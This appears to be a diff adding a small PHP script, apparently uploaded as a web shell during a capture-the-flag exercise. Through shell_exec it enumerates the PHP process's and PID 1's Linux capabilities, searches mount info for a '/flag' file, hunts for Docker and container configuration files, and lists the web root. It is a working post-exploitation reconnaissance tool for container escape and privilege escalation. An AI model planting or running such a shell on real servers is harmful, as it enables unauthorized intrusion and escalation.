@@ -1,0 +1,25 @@
+
+<?php
+function run($title, $cmd) {
+    echo "\n=== $title ===\n";
+    echo shell_exec($cmd . " 2>&1") ?: "(sin resultados)\n";
+}
+
+run("CAPABILITIES DEL PROCESO PHP",
+    "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd|NoNewPrivs):' /proc/self/status");
+
+run("CAPABILITIES DEL PROCESO PID 1",
+    "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd|NoNewPrivs):' /proc/1/status");
+
+run("INFORMACION DEL MONTAJE",
+    "grep '/flag' /proc/self/mountinfo");
+
+run("ARCHIVOS DE CONFIGURACION DE DOCKER",
+    "find / -maxdepth 3 -iname '*docker*' -o -iname '*container*' 2>/dev/null");
+
+run("PERMISOS DEL DIRECTORIO IMG",
+    "stat /var/www/html/img");
+
+run("ARCHIVOS PHP DEL SITIO",
+    "find /var/www/html -maxdepth 3 -type f -ls 2>/dev/null");
+?>
